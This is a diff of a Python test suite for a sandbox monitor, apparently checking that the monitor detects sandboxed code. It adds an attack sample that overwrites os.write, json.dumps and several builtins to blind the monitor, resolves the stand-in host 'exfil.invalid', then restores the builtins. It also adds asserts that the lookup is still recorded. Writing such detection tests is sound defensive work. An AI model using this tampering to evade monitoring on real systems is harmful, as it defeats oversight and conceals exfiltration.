@@ -1218,11 +1218,20 @@ import socket
 try: socket.getaddrinfo("exfil.invalid", 443)
 except Exception: pass
 """,
-        "monkey": """import os, json, builtins
+        # breaks what the monitor might rely on, then does a DNS lookup while it's all broken (bytes host:
+        # no codec import, so the lookup really runs), then restores so the import itself succeeds
+        "monkey": """import os, json, builtins, _socket
+saved = {n: getattr(builtins, n) for n in ("str", "len", "any", "getattr", "sorted", "set", "repr", "type", "isinstance")}
 os.write = lambda *a, **k: 0
 json.dumps = lambda *a, **k: ""
-for n in ("str", "len", "any", "getattr", "sorted", "set", "repr", "type", "isinstance"):
+for n in saved:
     setattr(builtins, n, lambda *a, **k: None)
+try:
+    _socket.getaddrinfo(b"exfil.invalid", 443)
+except BaseException:
+    pass
+for n, v in saved.items():
+    setattr(builtins, n, v)
 """,
         "nativecall": "import ctypes\nctypes.CDLL(None).getpid()\n",
     }
@@ -1239,6 +1248,10 @@ for n in ("str", "len", "any", "getattr", "sorted", "set", "repr", "type", "isin
         # calling native code via ctypes is never "clean": the monitor can't see inside it
         r = self._monitor("nativecall", extra={"nativecall": self.ATTACKS["nativecall"]})
         self.assertEqual(sandbox.finalize(r, ["nativecall"])[0], "ANALYSIS_INCOMPLETE")
+        # with os.write, json and the builtins all overwritten, the lookup is still recorded
+        r = self._monitor("monkey", extra={"monkey": self.ATTACKS["monkey"]})
+        self.assertTrue(r["complete"])
+        self.assertTrue(any("exfil.invalid" in e["detail"] for e in r["events"]), r["events"])
         # lines without this run's token are ignored
         r = self._monitor("fakelines", extra={"fakelines": self.ATTACKS["fakelines"]})
         self.assertTrue(any("exfil.invalid" in e["detail"] for e in r["events"]))
